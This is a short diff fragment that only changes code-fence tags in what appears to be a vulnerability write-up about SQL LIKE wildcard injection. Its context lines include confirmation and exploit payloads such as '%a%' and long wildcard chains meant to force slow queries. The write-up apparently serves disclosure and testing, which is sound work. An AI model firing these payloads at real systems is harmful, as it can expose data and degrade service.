@@ -49,7 +49,7 @@ Cookie: session=<valid_session_token>
 
 URL-decoded:
 
-```
+```text
 %n[^n]y[^j]l[^k]d[^l]h[^z]t[^k]b[^q]t[^q][^n]!%
 # % anchors scan for any position
 # [^n] negative character class (SQL Server): next char must NOT be 'n'
@@ -88,7 +88,7 @@ SELECT * FROM files WHERE filename LIKE '<stored_filename>'
 
 ### CONFIRM
 
-```
+```text
 Payload: %a%
 Expected: returns all rows (% matches everything) — confirms unescaped LIKE injection
 
@@ -98,7 +98,7 @@ Expected: returns rows where field is exactly one character long — confirms _ 
 
 ### EXPLOIT
 
-```
+```text
 # Low complexity — baseline delay
 Payload: %a%b%c%d%e%f%g%h%
 
